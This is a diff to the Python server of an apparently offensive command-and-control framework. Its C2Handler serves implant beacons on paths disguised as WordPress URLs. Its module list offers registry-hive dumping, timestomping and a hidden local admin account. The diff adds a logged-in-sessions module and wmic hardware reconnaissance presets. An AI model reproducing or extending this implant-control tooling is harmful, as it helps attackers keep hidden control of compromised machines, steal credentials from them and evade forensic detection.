@@ -212,6 +212,7 @@ MODULE_DESC = {
     'hostname':'get computer name',
     'tokeninfo':'check if token is elevated',
     'pipes':     'exec commands and capture output',
+    'logged-in': 'WTS session users',
     'dumphives': 'dump registry hives',
     'stomp':     'timestomp preset paths',
     'newadmin':   'hidden local admin',
@@ -239,7 +240,8 @@ PRESETS = {
     'ls':'dir',
     'time':'time /t & date /t',
 
-    'reboot':'shutdown /r /t 0 /f',
+    'sysinfo:hardware':'wmic cpu get name & wmic path win32_VideoController get name & wmic computersystem get totalphysicalmemory & wmic memorychip get capacity,speed,manufacturer,partnumber & wmic diskdrive get model,size & wmic baseboard get manufacturer,product & wmic bios get smbiosbiosversion',
+    'sysinfo:displays':'wmic path Win32_DesktopMonitor get Name,ScreenHeight,ScreenWidth,MonitorType',
 
     'dir:users':'dir c:\\users',
     'dir:programdata':'dir c:\\Programdata',
@@ -950,7 +952,10 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     display = '[red3]Failed to get token information[/red3]'
             elif self.path.startswith('/share/wp-content/plugins'):
                 val = display.strip()
-                display = f'[grey58]Implant PID: [/grey58][plum2]{val}[/plum2]'
+                if 'logged-on' in self.path:
+                    display = f'[grey58]Logged On: [/grey58][plum2]{val}[/plum2]'
+                else:
+                    display = f'[grey58]Implant PID: [/grey58][plum2]{val}[/plum2]'
             elif self.path == '/share/wp-content/blog' or self.path.startswith('/share/wp-content/blog/'):
                 val = display.strip()
                 display = f'[grey58]Token user: [/grey58][plum2]{val}[/plum2]'
@@ -979,7 +984,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     elif decoded:
                         log(
                             f"[grey50][𝒊] results POST #{post_seq}: {content_length} B "
-                            f"(final, {len(decoded)} B merged for OUT)[/grey50]"
+                            f"(final, {len(decoded)} B merged)[/grey50]"
                         )
                     else:
                         log(
